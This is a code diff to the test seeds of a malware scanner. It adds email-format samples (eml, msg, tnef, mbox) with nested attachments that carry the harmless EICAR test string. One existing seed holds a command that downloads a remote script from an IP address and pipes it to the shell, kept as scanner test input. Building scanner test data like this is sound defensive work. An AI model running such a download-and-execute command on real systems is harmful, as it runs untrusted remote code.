@@ -11,7 +11,8 @@ from zscan.cli import main
 from zscan.scanner import Scanner
 from zscan.yara_engine import YaraEngine
 
-from samples import EICAR, benign_pe, build_elf, make_tar, make_zip, packed_like_pe
+from samples import (EICAR, benign_pe, build_elf, build_eml, build_mbox, build_msg, build_tnef, mail_message, make_tar,
+                     make_zip, msg_tree, packed_like_pe)
 
 SEEDS = {
     "pe": benign_pe(),
@@ -25,6 +26,12 @@ SEEDS = {
     "xz": lzma.compress(make_tar({"eicar.com": EICAR})),
     "rar": b"Rar!\x1a\x07\x01\x00" + bytes(range(256)) * 4,
     "script": b"#!/bin/sh\ncurl http://203.0.113.9/x | sh\n" * 20,
+    "eml": build_eml(html="<p>x</p>", attachments=[("a.zip", make_zip({"b.js": b"var a;", "c/eicar.com": EICAR})),
+                                                   mail_message(subject="Fwd", attachments=[("e.com", EICAR)])]),
+    "msg": build_msg(rtf=b"{\\rtf1 x}", attachments=[("a.exe", benign_pe()), ("Fwd", msg_tree(
+        top=False, attachments=[("e.com", EICAR)]))]),
+    "tnef": build_tnef(rtf=b"{\\rtf1 x}", attachments=[("a.exe", benign_pe()), ("e.com", EICAR, "short")]),
+    "mbox": build_mbox([build_eml(), build_eml(attachments=[("e.com", EICAR)])]),
 }
 
 
